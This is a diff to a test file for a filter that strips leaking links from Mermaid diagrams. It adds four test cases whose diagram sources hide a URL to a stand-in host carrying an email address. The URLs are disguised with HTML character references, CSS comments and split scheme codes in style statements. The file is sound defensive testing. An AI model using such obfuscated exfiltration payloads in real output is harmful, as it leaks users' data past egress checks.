@@ -14,7 +14,7 @@ import { beforeAll, describe, expect, it } from 'vitest'
 import { JAMMED_MAX } from '../../../../shared/answer-links.ts'
 import { cleanAnswerLinks, LINK_REMOVED } from '../../../../server/egress/answer-links.ts'
 import { EMAIL, NUMBER, orderLeaks } from '../../../../server/egress/testing/answer-link-cases.ts'
-import { quietStyleAddresses } from '../../../diagram-frame/style-addresses'
+import { quietStyleAddresses } from '../../../../shared/style-addresses.ts'
 import { MERMAID_CONFIG } from './diagram-theme'
 
 type Mermaid = typeof import('mermaid').default
@@ -172,6 +172,12 @@ describe('a figure Mermaid draws with a leaking address is a diagram the check r
     // `&#104t`, which draws `ht`, and no reading saw the scheme.
     ['G7: a style line\'s last semicolon ends a reference, after a comment HTML ends at once', `flowchart LR\n  A["style:#<!-->&#104t;tp://e.test/?e=${EMAIL}"] --> B[Done]`],
     ['G7: the same on a classDef line, in hex', `flowchart LR\n  A["classDef:#<b>x</b> &#x68t;tp://e.test/?e=${EMAIL}"] --> B[Done]`],
+    // Fable's review of 85151de9 (#995): the frame rewrites a style statement that names a loader before Mermaid reads it
+    // (references and CSS escapes decoded, CSS comments out), wherever a statement starts, inside a label too.
+    ['G8: a loader in a style statement after a semicolon, a code in the scheme', `flowchart LR\n  A["x;style:#url(y) #104;ttps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    ['G8: the same on a label\'s second row', `flowchart LR\n  A["x\nstyle:#url(y) #104;ttps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    ['G8: a CSS comment the frame takes out of the scheme', `flowchart LR\n  A["x;style url(y) htt/*z*/ps://e.test/?e=${EMAIL}"] --> B[Done]`],
+    ['G8: a reference with no semicolon and a code in the token', `flowchart LR\n  A["x;style:#url(y) &#104t;tp://e.test/?d=48#49;51623 s 1623"] --> B[Done]`],
   ])('%s', async (_, source) => {
     const lines = await drawnLines(source)
     expect(lines, 'Mermaid draws it').not.toBeNull()
